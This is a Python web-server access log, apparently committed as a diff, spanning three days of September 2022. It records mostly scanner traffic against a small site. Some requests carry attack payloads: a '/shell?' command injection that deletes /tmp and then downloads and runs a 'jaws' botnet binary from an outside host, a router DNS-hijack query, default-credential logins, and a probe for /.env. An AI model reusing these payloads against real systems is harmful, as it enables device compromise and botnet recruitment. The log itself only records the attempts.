+149.5.173.16 - - [04/Sep/2022 13:22:11] code 404, message File not found
+149.5.173.16 - - [04/Sep/2022 13:22:11] "GET //myadmin/scripts/setup.php HTTP/1.1" 404 -
+149.5.173.16 - - [04/Sep/2022 13:22:11] code 404, message File not found
+149.5.173.16 - - [04/Sep/2022 13:22:11] "GET //MyAdmin/scripts/setup.php HTTP/1.1" 404 -
+92.118.39.88 - - [04/Sep/2022 13:44:42] "GET / HTTP/1.1" 200 -
+143.92.32.156 - - [04/Sep/2022 14:26:08] "GET / HTTP/1.1" 200 -
+188.255.247.232 - - [04/Sep/2022 14:35:10] "GET / HTTP/1.1" 200 -
+41.90.184.209 - - [04/Sep/2022 14:46:14] "GET / HTTP/1.1" 200 -
+185.196.220.70 - - [04/Sep/2022 15:24:13] "GET / HTTP/1.1" 200 -
+141.98.6.162 - - [04/Sep/2022 15:26:17] code 404, message File not found
+141.98.6.162 - - [04/Sep/2022 15:26:17] "GET /config/getuser?index=0 HTTP/1.1" 404 -
+194.26.228.174 - - [04/Sep/2022 15:32:12] code 404, message File not found
+194.26.228.174 - - [04/Sep/2022 15:32:12] "GET /dnscfg.cgi?dnsPrimary=128.0.104.18&dnsSecondary=128.0.104.33&dnsDynamic=0&dnsRefresh=1 HTTP/1.1" 404 -
+20.236.233.23 - - [04/Sep/2022 15:41:51] code 404, message File not found
+20.236.233.23 - - [04/Sep/2022 15:41:51] "GET /shell?cd+/tmp;rm+-rf+*;wget+0.0.0.0/jaws;sh+/tmp/jaws HTTP/1.1" 404 -
+2.57.122.98 - - [04/Sep/2022 15:42:04] "GET / HTTP/1.1" 200 -
+185.216.71.242 - - [04/Sep/2022 15:57:10] "GET / HTTP/1.1" 200 -
+185.216.71.242 - - [04/Sep/2022 15:57:10] code 501, message Unsupported method ('POST')
+185.216.71.242 - - [04/Sep/2022 15:57:10] "POST /HNAP1/ HTTP/1.1" 501 -
+2.57.122.98 - - [04/Sep/2022 16:10:17] "GET / HTTP/1.1" 200 -
+92.118.39.88 - - [04/Sep/2022 16:49:01] "GET / HTTP/1.1" 200 -
+143.255.242.222 - - [04/Sep/2022 18:04:17] "GET / HTTP/1.1" 200 -
+185.216.71.182 - - [04/Sep/2022 18:23:00] "GET / HTTP/1.1" 200 -
+185.216.71.182 - - [04/Sep/2022 18:23:00] code 501, message Unsupported method ('POST')
+185.216.71.182 - - [04/Sep/2022 18:23:00] "POST /HNAP1/ HTTP/1.1" 501 -
+2.57.122.98 - - [04/Sep/2022 18:27:17] "GET / HTTP/1.1" 200 -
+172.104.242.173 - - [04/Sep/2022 19:11:11] code 400, message Bad request version ('¯+\xadKkÅà\\s\x9c½Ë')
+172.104.242.173 - - [04/Sep/2022 19:11:11] "º«d¡EZCÛMî^ý¿9 XÔ>Ä<àÏ¬ 9×½Ë" 400 -
+122.140.186.180 - - [04/Sep/2022 19:46:27] "GET / HTTP/1.1" 200 -
+122.140.186.180 - - [04/Sep/2022 19:46:28] code 404, message File not found
+122.140.186.180 - - [04/Sep/2022 19:46:28] "GET /HNAP1/ HTTP/1.1" 404 -
+existing user:
+socket recv FAILED - 172.58.219.41 : 46427
+45.61.185.76 - - [04/Sep/2022 20:26:30] "GET / HTTP/1.1" 200 -
+existing user:
+socket recv FAILED - 108.20.156.241 : 50938
+socket send failed
+185.196.220.70 - - [04/Sep/2022 21:30:39] "GET / HTTP/1.1" 200 -
+54.193.129.227 - - [04/Sep/2022 21:55:26] "GET / HTTP/1.1" 200 -
+94.236.193.137 - - [04/Sep/2022 22:01:33] "GET / HTTP/1.1" 200 -
+128.14.133.58 - - [04/Sep/2022 22:40:04] code 404, message File not found
+128.14.133.58 - - [04/Sep/2022 22:40:04] "GET /admin/ HTTP/1.1" 404 -
+64.9.251.151 - - [04/Sep/2022 22:44:10] "GET /styles.css?16 HTTP/1.1" 304 -
+64.9.251.151 - - [04/Sep/2022 22:44:10] "GET /main.js?v=27 HTTP/1.1" 304 -
+existing user: Andrew
+2.57.122.209 - - [04/Sep/2022 22:45:00] code 404, message File not found
+2.57.122.209 - - [04/Sep/2022 22:45:00] "GET http://example.com/ HTTP/1.1" 404 -
+socket recv FAILED - 64.9.251.151 : 17622
+socket send failed
+existing user: Andrew
+73.117.190.218 - - [04/Sep/2022 23:23:13] "GET / HTTP/1.1" 304 -
+73.117.190.218 - - [04/Sep/2022 23:23:14] "GET /styles.css?16 HTTP/1.1" 304 -
+73.117.190.218 - - [04/Sep/2022 23:23:14] "GET /main.js?v=27 HTTP/1.1" 304 -
+existing user:
+socket recv FAILED - 73.117.190.218 : 59534
+185.216.71.180 - - [04/Sep/2022 23:32:09] "GET / HTTP/1.1" 200 -
+185.216.71.180 - - [04/Sep/2022 23:32:09] code 501, message Unsupported method ('POST')
+185.216.71.180 - - [04/Sep/2022 23:32:09] "POST /debug.cgi HTTP/1.1" 501 -
+socket recv FAILED - 64.9.251.151 : 40430
+existing user:
+socket recv FAILED - 73.117.190.218 : 59634
+existing user:
+socket recv FAILED - 73.117.190.218 : 59774
+20.151.44.240 - - [05/Sep/2022 00:13:18] code 404, message File not found
+20.151.44.240 - - [05/Sep/2022 00:13:18] "GET /shell?cd+/tmp;rm+-rf+*;wget+0.0.0.0/jaws;sh+/tmp/jaws HTTP/1.1" 404 -
+143.92.32.156 - - [05/Sep/2022 00:18:11] "GET / HTTP/1.1" 200 -
+45.61.185.76 - - [05/Sep/2022 00:32:11] "GET / HTTP/1.1" 200 -
+34.140.248.32 - - [05/Sep/2022 00:48:54] "GET / HTTP/1.1" 200 -
+192.241.219.53 - - [05/Sep/2022 01:55:28] "GET / HTTP/1.1" 200 -
+141.98.6.162 - - [05/Sep/2022 02:07:46] code 404, message File not found
+141.98.6.162 - - [05/Sep/2022 02:07:46] "GET /config/getuser?index=0 HTTP/1.1" 404 -
+193.106.29.122 - - [05/Sep/2022 03:03:50] "GET / HTTP/1.0" 200 -
+185.216.71.180 - - [05/Sep/2022 03:23:26] "GET / HTTP/1.1" 200 -
+185.216.71.180 - - [05/Sep/2022 03:23:29] code 501, message Unsupported method ('POST')
+185.216.71.180 - - [05/Sep/2022 03:23:29] "POST /debug.cgi HTTP/1.1" 501 -
+192.241.213.162 - - [05/Sep/2022 03:28:03] code 404, message File not found
+192.241.213.162 - - [05/Sep/2022 03:28:03] "GET /ReportServer HTTP/1.1" 404 -
+128.14.141.34 - - [05/Sep/2022 03:40:02] "GET / HTTP/1.1" 200 -
+94.102.61.10 - - [05/Sep/2022 04:08:49] "GET /static/icon192.png HTTP/1.1" 200 -
+94.102.61.10 - - [05/Sep/2022 04:08:49] "GET /static/icon48.png HTTP/1.1" 200 -
+94.102.61.10 - - [05/Sep/2022 04:08:50] "GET / HTTP/1.1" 200 -
+----------------------------------------
+Exception happened during processing of request from ('20.39.221.204', 55048)
+Traceback (most recent call last):
+  File "/usr/lib/python3.7/socketserver.py", line 650, in process_request_thread
+    self.finish_request(request, client_address)
+  File "/usr/lib/python3.7/socketserver.py", line 360, in finish_request
+    self.RequestHandlerClass(request, client_address, self)
+  File "/usr/lib/python3.7/http/server.py", line 646, in __init__
+    super().__init__(*args, **kwargs)
+  File "/usr/lib/python3.7/socketserver.py", line 720, in __init__
+    self.handle()
+  File "/usr/lib/python3.7/http/server.py", line 426, in handle
+    self.handle_one_request()
+  File "/usr/lib/python3.7/http/server.py", line 394, in handle_one_request
+    self.raw_requestline = self.rfile.readline(65537)
+  File "/usr/lib/python3.7/socket.py", line 589, in readinto
+    return self._sock.recv_into(b)
+ConnectionResetError: [Errno 104] Connection reset by peer
+----------------------------------------
+20.39.221.204 - - [05/Sep/2022 05:39:24] code 404, message File not found
+20.39.221.204 - - [05/Sep/2022 05:39:24] "HEAD /robots.txt HTTP/1.0" 404 -
+91.250.242.12 - - [05/Sep/2022 06:11:26] "GET / HTTP/1.1" 200 -
+165.22.206.231 - - [05/Sep/2022 06:11:34] "GET /static/icon192.png HTTP/1.1" 200 -
+68.183.159.229 - - [05/Sep/2022 06:11:34] "GET /static/icon48.png HTTP/1.1" 200 -
+64.62.197.197 - - [05/Sep/2022 06:13:24] "GET / HTTP/1.1" 200 -
+64.62.197.210 - - [05/Sep/2022 06:16:20] code 404, message File not found
+64.62.197.210 - - [05/Sep/2022 06:16:20] "GET /favicon.ico HTTP/1.1" 404 -
+185.216.71.181 - - [05/Sep/2022 06:17:31] "GET / HTTP/1.1" 200 -
+185.216.71.181 - - [05/Sep/2022 06:17:36] code 501, message Unsupported method ('POST')
+185.216.71.181 - - [05/Sep/2022 06:17:36] "POST /HNAP1/ HTTP/1.1" 501 -
+92.118.39.88 - - [05/Sep/2022 06:24:23] "GET / HTTP/1.1" 200 -
+2.57.122.98 - - [05/Sep/2022 07:03:26] "GET / HTTP/1.1" 200 -
+120.79.133.174 - - [05/Sep/2022 07:03:26] "GET / HTTP/1.1" 200 -
+45.95.55.245 - - [05/Sep/2022 07:46:02] code 501, message Unsupported method ('CONNECT')
+45.95.55.245 - - [05/Sep/2022 07:46:02] "CONNECT google.com:443 HTTP/1.1" 501 -
+----------------------------------------
+Exception happened during processing of request from ('167.248.133.62', 52000)
+Traceback (most recent call last):
+  File "/usr/lib/python3.7/socketserver.py", line 650, in process_request_thread
+    self.finish_request(request, client_address)
+  File "/usr/lib/python3.7/socketserver.py", line 360, in finish_request
+    self.RequestHandlerClass(request, client_address, self)
+  File "/usr/lib/python3.7/http/server.py", line 646, in __init__
+    super().__init__(*args, **kwargs)
+  File "/usr/lib/python3.7/socketserver.py", line 720, in __init__
+    self.handle()
+  File "/usr/lib/python3.7/http/server.py", line 426, in handle
+    self.handle_one_request()
+  File "/usr/lib/python3.7/http/server.py", line 394, in handle_one_request
+    self.raw_requestline = self.rfile.readline(65537)
+  File "/usr/lib/python3.7/socket.py", line 589, in readinto
+    return self._sock.recv_into(b)
+ConnectionResetError: [Errno 104] Connection reset by peer
+----------------------------------------
+167.248.133.62 - - [05/Sep/2022 09:14:47] "GET / HTTP/1.1" 200 -
+167.248.133.62 - - [05/Sep/2022 09:14:47] "GET / HTTP/1.1" 200 -
+167.248.133.62 - - [05/Sep/2022 09:14:47] code 505, message Invalid HTTP version (2.0)
+167.248.133.62 - - [05/Sep/2022 09:14:47] "PRI * HTTP/2.0" 505 -
+167.248.133.62 - - [05/Sep/2022 09:14:47] "GET /static/icon48.png HTTP/1.1" 200 -
+167.248.133.62 - - [05/Sep/2022 09:14:47] "GET /static/icon192.png HTTP/1.1" 200 -
+167.248.133.62 - - [05/Sep/2022 09:14:47] code 404, message File not found
+167.248.133.62 - - [05/Sep/2022 09:14:47] "GET /favicon.ico HTTP/1.1" 404 -
+2.57.122.98 - - [05/Sep/2022 09:19:46] "GET / HTTP/1.1" 200 -
+128.199.56.57 - - [05/Sep/2022 09:26:38] "GET / HTTP/1.0" 200 -
+188.211.212.237 - - [05/Sep/2022 09:28:11] "GET / HTTP/1.1" 200 -
+45.250.65.130 - - [05/Sep/2022 09:59:17] "GET / HTTP/1.1" 200 -
+14.102.102.146 - - [05/Sep/2022 11:03:28] "GET / HTTP/1.1" 200 -
+95.161.131.237 - - [05/Sep/2022 11:17:04] "GET / HTTP/1.1" 200 -
+2.57.122.98 - - [05/Sep/2022 11:35:06] "GET / HTTP/1.1" 200 -
+71.6.232.5 - - [05/Sep/2022 11:36:25] "GET / HTTP/1.1" 200 -
+192.241.213.196 - - [05/Sep/2022 12:07:23] code 404, message File not found
+192.241.213.196 - - [05/Sep/2022 12:07:23] "GET /manager/text/list HTTP/1.1" 404 -
+2.57.122.98 - - [05/Sep/2022 12:26:43] "GET / HTTP/1.1" 200 -
+192.241.192.37 - - [05/Sep/2022 12:47:54] code 404, message File not found
+192.241.192.37 - - [05/Sep/2022 12:47:54] "GET /manager/html HTTP/1.1" 404 -
+198.98.59.132 - - [05/Sep/2022 12:52:33] "GET / HTTP/1.1" 200 -
+94.102.61.10 - - [05/Sep/2022 13:03:08] "GET / HTTP/1.1" 200 -
+103.53.110.148 - - [05/Sep/2022 13:34:15] "GET / HTTP/1.1" 200 -
+92.118.39.88 - - [05/Sep/2022 14:11:14] "GET / HTTP/1.1" 200 -
+51.13.181.144 - - [05/Sep/2022 14:15:31] "GET /.env HTTP/1.1" 200 -
+51.13.181.144 - - [05/Sep/2022 14:15:31] code 501, message Unsupported method ('POST')
+51.13.181.144 - - [05/Sep/2022 14:15:31] "POST / HTTP/1.1" 501 -
+43.158.217.16 - - [05/Sep/2022 14:22:35] "GET / HTTP/1.1" 200 -
+2.57.122.98 - - [05/Sep/2022 15:01:16] "GET / HTTP/1.1" 200 -
+61.1.26.145 - - [05/Sep/2022 17:10:00] "GET / HTTP/1.1" 200 -
+156.214.77.106 - - [05/Sep/2022 17:36:35] code 404, message File not found
+156.214.77.106 - - [05/Sep/2022 17:36:35] "GET /shell?cd+/tmp;rm+-rf+*;wget+botnet.psscc.cn/jaws;sh+/tmp/jaws HTTP/1.1" 404 -
+156.214.77.106 - - [05/Sep/2022 17:36:36] code 404, message File not found
+156.214.77.106 - - [05/Sep/2022 17:36:36] "GET /shell?cd+/tmp;rm+-rf+*;wget+botnet.psscc.cn/jaws;sh+/tmp/jaws HTTP/1.1" 404 -
+5.181.80.37 - - [05/Sep/2022 17:51:47] code 404, message File not found
+5.181.80.37 - - [05/Sep/2022 17:51:47] "GET //myadmin/scripts/setup.php HTTP/1.1" 404 -
+----------------------------------------
+Exception happened during processing of request from ('96.237.251.171', 63779)
+Traceback (most recent call last):
+  File "/usr/lib/python3.7/socketserver.py", line 650, in process_request_thread
+    self.finish_request(request, client_address)
+  File "/usr/lib/python3.7/socketserver.py", line 360, in finish_request
+    self.RequestHandlerClass(request, client_address, self)
+  File "/usr/lib/python3.7/http/server.py", line 646, in __init__
+    super().__init__(*args, **kwargs)
+  File "/usr/lib/python3.7/socketserver.py", line 720, in __init__
+    self.handle()
+  File "/usr/lib/python3.7/http/server.py", line 426, in handle
+    self.handle_one_request()
+  File "/usr/lib/python3.7/http/server.py", line 394, in handle_one_request
+    self.raw_requestline = self.rfile.readline(65537)
+  File "/usr/lib/python3.7/socket.py", line 589, in readinto
+    return self._sock.recv_into(b)
+ConnectionResetError: [Errno 104] Connection reset by peer
+----------------------------------------
+92.118.39.88 - - [05/Sep/2022 18:52:24] "GET / HTTP/1.1" 200 -
+2.57.122.98 - - [05/Sep/2022 19:02:42] "GET / HTTP/1.1" 200 -
+93.170.200.2 - - [05/Sep/2022 20:20:40] "GET / HTTP/1.1" 200 -
+103.119.144.59 - - [05/Sep/2022 22:27:11] "GET / HTTP/1.0" 200 -
+192.168.86.1 - - [05/Sep/2022 22:45:53] "GET /styles.css?16 HTTP/1.1" 304 -
+192.168.86.1 - - [05/Sep/2022 22:45:53] "GET /main.js?v=27 HTTP/1.1" 304 -
+existing user:
+socket recv FAILED - 192.168.86.1 : 35982
+36.37.166.138 - - [06/Sep/2022 00:12:50] "GET / HTTP/1.1" 200 -
+34.76.96.55 - - [06/Sep/2022 00:37:45] "GET / HTTP/1.1" 200 -
+45.13.227.122 - - [06/Sep/2022 01:02:50] code 501, message Unsupported method ('POST')
+45.13.227.122 - - [06/Sep/2022 01:02:50] "POST /boaform/admin/formLogin HTTP/1.1" 501 -
+128.1.248.26 - - [06/Sep/2022 01:08:32] "GET / HTTP/1.1" 200 -
+192.241.203.69 - - [06/Sep/2022 01:55:55] "GET / HTTP/1.1" 200 -
+154.89.5.116 - - [06/Sep/2022 02:10:28] "GET / HTTP/1.0" 200 -
+41.37.20.152 - - [06/Sep/2022 02:11:17] code 404, message File not found
+41.37.20.152 - - [06/Sep/2022 02:11:17] "GET /shell?cd+/tmp;rm+-rf+*;wget+botnet.psscc.cn/jaws;sh+/tmp/jaws HTTP/1.1" 404 -
+45.61.185.76 - - [06/Sep/2022 02:15:20] "GET / HTTP/1.1" 200 -
+185.189.182.234 - - [06/Sep/2022 02:25:15] "GET / HTTP/1.1" 200 -
+198.98.59.132 - - [06/Sep/2022 02:48:26] code 501, message Unsupported method ('POST')
+198.98.59.132 - - [06/Sep/2022 02:48:26] "POST /boaform/admin/formLogin HTTP/1.1" 501 -
+----------------------------------------
+Exception happened during processing of request from ('167.94.138.62', 48756)
+Traceback (most recent call last):
+  File "/usr/lib/python3.7/socketserver.py", line 650, in process_request_thread
+    self.finish_request(request, client_address)
+  File "/usr/lib/python3.7/socketserver.py", line 360, in finish_request
+    self.RequestHandlerClass(request, client_address, self)
+  File "/usr/lib/python3.7/http/server.py", line 646, in __init__
+    super().__init__(*args, **kwargs)
+  File "/usr/lib/python3.7/socketserver.py", line 720, in __init__
+    self.handle()
+  File "/usr/lib/python3.7/http/server.py", line 426, in handle
+    self.handle_one_request()
+  File "/usr/lib/python3.7/http/server.py", line 394, in handle_one_request
+    self.raw_requestline = self.rfile.readline(65537)
+  File "/usr/lib/python3.7/socket.py", line 589, in readinto
+    return self._sock.recv_into(b)
+ConnectionResetError: [Errno 104] Connection reset by peer
+----------------------------------------
+167.94.138.62 - - [06/Sep/2022 02:48:51] "GET / HTTP/1.1" 200 -
+167.94.138.62 - - [06/Sep/2022 02:48:51] "GET / HTTP/1.1" 200 -
+167.94.138.62 - - [06/Sep/2022 02:48:51] code 505, message Invalid HTTP version (2.0)
+167.94.138.62 - - [06/Sep/2022 02:48:51] "PRI * HTTP/2.0" 505 -
+167.94.138.62 - - [06/Sep/2022 02:48:51] "GET /static/icon48.png HTTP/1.1" 200 -
+167.94.138.62 - - [06/Sep/2022 02:48:51] "GET /static/icon192.png HTTP/1.1" 200 -
+167.94.138.62 - - [06/Sep/2022 02:48:52] code 404, message File not found
+167.94.138.62 - - [06/Sep/2022 02:48:52] "GET /favicon.ico HTTP/1.1" 404 -
+89.114.212.107 - - [06/Sep/2022 02:49:20] "GET / HTTP/1.1" 200 -
+156.216.105.161 - - [06/Sep/2022 03:05:49] code 404, message File not found
+156.216.105.161 - - [06/Sep/2022 03:05:49] "GET /shell?cd+/tmp;rm+-rf+*;wget+botnet.psscc.cn/jaws;sh+/tmp/jaws HTTP/1.1" 404 -
+197.63.151.16 - - [06/Sep/2022 03:47:33] code 404, message File not found
+197.63.151.16 - - [06/Sep/2022 03:47:33] "GET /shell?cd+/tmp;rm+-rf+*;wget+botnet.psscc.cn/jaws;sh+/tmp/jaws HTTP/1.1" 404 -
+202.164.131.24 - - [06/Sep/2022 04:20:48] code 404, message File not found
+202.164.131.24 - - [06/Sep/2022 04:20:48] "GET /boaform/admin/formLogin?username=admin&psd=admin HTTP/1.0" 404 -
+128.14.133.58 - - [06/Sep/2022 04:26:47] "GET / HTTP/1.1" 200 -
+52.214.236.249 - - [06/Sep/2022 04:59:36] code 404, message File not found
+52.214.236.249 - - [06/Sep/2022 04:59:36] "GET /robots.txt HTTP/1.1" 404 -
+52.214.236.249 - - [06/Sep/2022 04:59:36] "GET / HTTP/1.1" 200 -
+66.240.236.116 - - [06/Sep/2022 06:01:42] "GET / HTTP/1.1" 200 -
+2.57.122.98 - - [06/Sep/2022 06:14:53] "GET / HTTP/1.1" 200 -
+198.235.24.35 - - [06/Sep/2022 06:14:59] "GET / HTTP/1.1" 200 -
+162.62.191.231 - - [06/Sep/2022 06:41:27] "GET / HTTP/1.1" 200 -
+209.141.49.169 - - [06/Sep/2022 06:41:36] "GET / HTTP/1.1" 200 -
+104.28.242.56 - - [06/Sep/2022 06:41:42] code 404, message File not found
+104.28.242.56 - - [06/Sep/2022 06:41:42] "GET /favicon.ico HTTP/1.1" 404 -
+209.141.36.231 - - [06/Sep/2022 06:42:06] "GET / HTTP/1.1" 200 -
+209.141.35.128 - - [06/Sep/2022 06:42:06] code 404, message File not found
+209.141.35.128 - - [06/Sep/2022 06:42:06] "GET /favicon.ico HTTP/1.1" 404 -
+197.63.70.185 - - [06/Sep/2022 07:22:23] code 404, message File not found
+197.63.70.185 - - [06/Sep/2022 07:22:23] "GET /shell?cd+/tmp;rm+-rf+*;wget+botnet.psscc.cn/jaws;sh+/tmp/jaws HTTP/1.1" 404 -
+197.63.70.185 - - [06/Sep/2022 07:22:25] code 404, message File not found
+197.63.70.185 - - [06/Sep/2022 07:22:25] "GET /shell?cd+/tmp;rm+-rf+*;wget+botnet.psscc.cn/jaws;sh+/tmp/jaws HTTP/1.1" 404 -
+95.161.131.237 - - [06/Sep/2022 07:45:17] "GET / HTTP/1.1" 200 -
+212.224.88.129 - - [06/Sep/2022 08:00:25] "GET / HTTP/1.1" 200 -
+36.108.170.121 - - [06/Sep/2022 08:19:19] "GET / HTTP/1.1" 200 -
+----------------------------------------
+Exception happened during processing of request from ('20.39.221.204', 59290)
+Traceback (most recent call last):
+  File "/usr/lib/python3.7/socketserver.py", line 650, in process_request_thread
+    self.finish_request(request, client_address)
+  File "/usr/lib/python3.7/socketserver.py", line 360, in finish_request
+    self.RequestHandlerClass(request, client_address, self)
+  File "/usr/lib/python3.7/http/server.py", line 646, in __init__
+    super().__init__(*args, **kwargs)
+  File "/usr/lib/python3.7/socketserver.py", line 720, in __init__
+    self.handle()
+  File "/usr/lib/python3.7/http/server.py", line 426, in handle
+    self.handle_one_request()
+  File "/usr/lib/python3.7/http/server.py", line 394, in handle_one_request
+    self.raw_requestline = self.rfile.readline(65537)
+  File "/usr/lib/python3.7/socket.py", line 589, in readinto
+    return self._sock.recv_into(b)
+ConnectionResetError: [Errno 104] Connection reset by peer
+----------------------------------------
+20.39.221.204 - - [06/Sep/2022 08:23:04] code 404, message File not found
+20.39.221.204 - - [06/Sep/2022 08:23:04] "HEAD /robots.txt HTTP/1.0" 404 -
+64.62.197.107 - - [06/Sep/2022 08:24:04] "GET / HTTP/1.1" 200 -
+64.62.197.109 - - [06/Sep/2022 08:27:45] code 404, message File not found
+64.62.197.109 - - [06/Sep/2022 08:27:45] "GET /favicon.ico HTTP/1.1" 404 -
+185.216.71.181 - - [06/Sep/2022 08:30:40] "GET / HTTP/1.1" 200 -
+185.216.71.181 - - [06/Sep/2022 08:30:43] code 501, message Unsupported method ('POST')
+185.216.71.181 - - [06/Sep/2022 08:30:43] "POST /debug.cgi HTTP/1.1" 501 -
+200.53.20.122 - - [06/Sep/2022 08:49:02] "GET / HTTP/1.1" 200 -
+185.216.71.242 - - [06/Sep/2022 09:45:00] "GET / HTTP/1.1" 200 -
+185.216.71.242 - - [06/Sep/2022 09:45:05] code 501, message Unsupported method ('POST')
+185.216.71.242 - - [06/Sep/2022 09:45:05] "POST /debug.cgi HTTP/1.1" 501 -
+179.60.149.55 - - [06/Sep/2022 09:49:41] code 400, message Bad HTTP/0.9 request type ('\x03\x00\x00/*à\x00\x00\x00\x00\x00Cookie:')
+179.60.149.55 - - [06/Sep/2022 09:49:41] "/*àCookie: mstshash=Administr" 400 -
+185.216.71.180 - - [06/Sep/2022 09:51:42] "GET / HTTP/1.1" 200 -
+185.216.71.180 - - [06/Sep/2022 09:51:48] code 501, message Unsupported method ('POST')
+185.216.71.180 - - [06/Sep/2022 09:51:48] "POST /debug.cgi HTTP/1.1" 501 -
+existing user:
+socket recv FAILED - 144.212.128.4 : 36878
+91.191.209.142 - - [06/Sep/2022 10:35:59] code 400, message Bad request syntax ('\x03\x00\x00\x13\x0eà\x00\x00\x00\x00\x00\x01\x00\x08\x00\x03\x00\x00\x00')
+91.191.209.142 - - [06/Sep/2022 10:35:59] "" 400 -
+194.26.228.174 - - [06/Sep/2022 10:48:05] code 501, message Unsupported method ('POST')
+194.26.228.174 - - [06/Sep/2022 10:48:05] "POST /dnscfg.cgi?dnsPrimary=128.0.104.18&dnsSecondary=128.0.104.18&dnsDynamic=0&dnsRefresh=1&dnsIfcsList= HTTP/1.
+1" 501 -
+2.57.122.98 - - [06/Sep/2022 10:54:34] "GET / HTTP/1.1" 200 -
+92.118.39.88 - - [06/Sep/2022 11:20:16] "GET / HTTP/1.1" 200 -
+168.227.180.247 - - [06/Sep/2022 11:55:07] "GET / HTTP/1.1" 200 -
+8.40.167.29 - - [06/Sep/2022 12:11:43] "GET / HTTP/1.1" 200 -
+45.61.185.76 - - [06/Sep/2022 12:11:48] "GET / HTTP/1.1" 200 -
+185.216.71.180 - - [06/Sep/2022 12:36:38] "GET / HTTP/1.1" 200 -
+185.216.71.180 - - [06/Sep/2022 12:36:39] code 501, message Unsupported method ('POST')
+185.216.71.180 - - [06/Sep/2022 12:36:39] "POST /debug.cgi HTTP/1.1" 501 -
+2.57.122.98 - - [06/Sep/2022 12:42:44] "GET / HTTP/1.1" 200 -
+151.246.131.182 - - [06/Sep/2022 13:18:09] "GET / HTTP/1.1" 200 -
+23.251.102.74 - - [06/Sep/2022 13:24:21] "GET / HTTP/1.1" 200 -
+139.255.93.18 - - [06/Sep/2022 13:31:05] "GET / HTTP/1.1" 200 -
+198.235.24.12 - - [06/Sep/2022 13:35:05] code 400, message Bad request version ('À(À$À\x14À')                                                   T¢U«gà¢éÆu~°
+#?hÌÌÀ/À+À0À,ÀÀÀ'À#ÀÀ À(À$ÀÀ" 400 -12 - - [06/Sep/2022 13:35:05] "ÊÆ\üöÒ%IKïEí
+143.244.132.128 - - [06/Sep/2022 13:44:06] "GET / HTTP/1.1" 200 -
+129.232.191.10 - - [06/Sep/2022 14:24:58] code 404, message File not found
+129.232.191.10 - - [06/Sep/2022 14:24:58] "GET /admin/config.php HTTP/1.1" 404 -
+120.224.39.249 - - [06/Sep/2022 15:28:41] "GET / HTTP/1.1" 200 -
+180.149.125.165 - - [06/Sep/2022 15:44:35] "GET / HTTP/1.1" 200 -
+179.60.149.21 - - [06/Sep/2022 16:51:47] code 400, message Bad HTTP/0.9 request type ('\x03\x00\x00/*à\x00\x00\x00\x00\x00Cookie:')
+179.60.149.21 - - [06/Sep/2022 16:51:47] "/*àCookie: mstshash=Administr" 400 -
+92.118.39.88 - - [06/Sep/2022 17:56:43] "GET / HTTP/1.1" 200 -
+185.216.71.242 - - [06/Sep/2022 18:00:11] "GET / HTTP/1.1" 200 -
+185.216.71.242 - - [06/Sep/2022 18:00:13] code 501, message Unsupported method ('POST')
+185.216.71.242 - - [06/Sep/2022 18:00:13] "POST /debug.cgi HTTP/1.1" 501 -
+94.102.61.10 - - [06/Sep/2022 18:07:36] "GET /static/icon192.png HTTP/1.1" 200 -
+94.102.61.10 - - [06/Sep/2022 18:07:36] "GET /static/icon48.png HTTP/1.1" 200 -
+94.102.61.10 - - [06/Sep/2022 18:07:36] "GET / HTTP/1.1" 200 -
+
+
+
+
